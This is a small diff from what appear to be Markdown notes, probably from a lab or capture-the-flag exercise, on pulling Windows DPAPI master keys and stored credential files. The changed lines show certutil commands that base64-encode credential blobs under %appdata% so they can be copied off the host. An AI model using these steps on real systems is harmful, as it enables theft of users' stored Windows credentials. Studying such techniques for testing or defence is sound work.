@@ -13,9 +13,9 @@ Get master key
 * Read base64 to easy copy: `C:\Users\security\AppData\Roaming\Microsoft\Protect\S-1-5-21-953262931-566350628-63446256-1001>type C:\temp\caca`
 
 Get credentials
-* `credentials stored in %appdata%\Microsoft\Credentials\<credentials>`
-* `C:\Users\security\AppData\Roaming\Microsoft\Credentials>certutil -encode 51AB168BE4BDB3A603DADE4F8CA81290 C:\temp\pipi`
-* `C:\Users\security\AppData\Roaming\Microsoft\Credentials>type C:\temp\pipi`
+* Credentials stored in `%appdata%\Microsoft\Credentials\<credentials>`
+* Encode to base64 to easy copy `C:\Users\security\AppData\Roaming\Microsoft\Credentials>certutil -encode 51AB168BE4BDB3A603DADE4F8CA81290 C:\temp\pipi`
+* Read base64 to easy copy: `C:\Users\security\AppData\Roaming\Microsoft\Credentials>type C:\temp\pipi`
 
 
 
